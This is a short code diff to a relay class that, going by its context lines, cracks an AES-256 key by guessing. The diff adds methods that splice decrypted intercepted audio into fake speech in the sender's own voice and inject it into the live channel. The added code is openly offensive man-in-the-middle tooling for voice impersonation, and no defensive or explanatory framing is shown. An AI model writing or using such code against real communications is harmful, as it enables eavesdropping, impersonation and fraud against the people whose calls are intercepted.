@@ -170,6 +170,24 @@ class InspectionRelay:
                     f"({r['tries']:,} guesses, {r['secs']:.1f}s) - AES-256 key recovered ***")
         return self.aes_key
 
+    def senders_voice_fake(self, order=None):
+        out = self.recover_all()
+        if not out:
+            return None
+        direction, pcm, rate = out[-1]
+        from . import analysis
+        spliced = analysis.splice_voice(pcm, rate, order=order)
+        return spliced, rate
+
+    def inject_in_senders_voice(self, order=None) -> bool:
+        res = self.senders_voice_fake(order=order)
+        if not res:
+            return False
+        pcm, rate = res
+        self.on_log("[relay] *** building a FAKE in the sender's own voice (spliced from the "
+                    "decrypted real audio) ***")
+        return self.inject_fake(pcm, rate)
+
     def inject_fake(self, pcm: bytes, rate: int = 16000) -> bool:
         with self._inject_lock:
             if not self.source_transmitting:
